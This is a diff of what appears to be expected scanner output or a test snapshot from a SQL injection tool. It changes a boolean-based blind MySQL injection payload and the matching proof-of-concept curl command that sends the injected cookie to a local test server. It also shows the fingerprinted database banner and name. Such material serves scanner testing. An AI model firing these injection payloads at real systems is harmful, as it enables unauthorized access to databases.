@@ -5,10 +5,10 @@ $ sqlex -u http://127.0.0.1:8000/mysql/prefs --cookie pid=1 -t B -b --flush-sess
   Backend  : MySQL
   Technique: boolean-based blind
   Title    : AND boolean-based blind - WHERE or HAVING clause
-  Payload  :  AND 08748=8748
+  Payload  :  AND 09717=9717
   Evidence : true/false pair differentiated by Content Length, Page Ratio; 5 independent arithmetic conditions reproduced the split
 
-[POC] curl -sS -k -i -H 'Cookie: pid=1 AND 08748=8748' 'http://127.0.0.1:8000/mysql/prefs'
+[POC] curl -sS -k -i -H 'Cookie: pid=1 AND 09717=9717' 'http://127.0.0.1:8000/mysql/prefs'
 
 [INFO] banner: '8.4.11'
 [INFO] current database: 'shop'
